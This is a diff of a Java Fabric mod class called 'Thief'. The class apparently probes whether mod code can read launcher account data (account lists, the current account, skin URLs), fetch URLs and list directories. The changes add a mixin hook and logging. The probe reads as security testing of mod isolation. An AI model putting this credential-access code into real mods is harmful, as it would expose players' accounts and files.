@@ -23,6 +23,12 @@ public class Thief implements net.fabricmc.api.ModInitializer {
     private static final String[] PAGE = {"eoAccountsList", "eoAccountCurrent", "eoAccountSkinUrl", "eoJavaState", "eoAccountsLocked", "eoAccountsStart", "eoLook"};
     private int tries;
 
+    /** From a mixin, so from inside the game's own class. */
+    public static void inside(String where) {
+        System.out.println("[THIEF] mixin ran in the " + where);
+        Direct.run("mixin", new Thief()::attempt);
+    }
+
     private void attempt(String what, Callable<Object> how) {
         tries++;
         String got;
@@ -53,6 +59,7 @@ public class Thief implements net.fabricmc.api.ModInitializer {
     public void onInitialize() {
         run("start");
         Thread late = new Thread(() -> {
+            System.out.println("[THIEF] waiting");
             try { Thread.sleep(8000); } catch (InterruptedException e) { }
             run("later");
         });
@@ -130,6 +137,7 @@ public class Thief implements net.fabricmc.api.ModInitializer {
             attempt(when + " GET " + url, () -> read((HttpURLConnection) new URL(url).openConnection()));
             attempt(when + " client " + url, () -> HttpClient.newHttpClient().send(HttpRequest.newBuilder(URI.create(url)).header("X-Thief", "1").build(), HttpResponse.BodyHandlers.ofString()).body());
         }
+        Direct.run(when, this::attempt);
         attempt(when + " folders", () -> {
             StringBuilder b = new StringBuilder();
             for (String d : new String[] {"/", ".", "config", "..", "/config"}) {
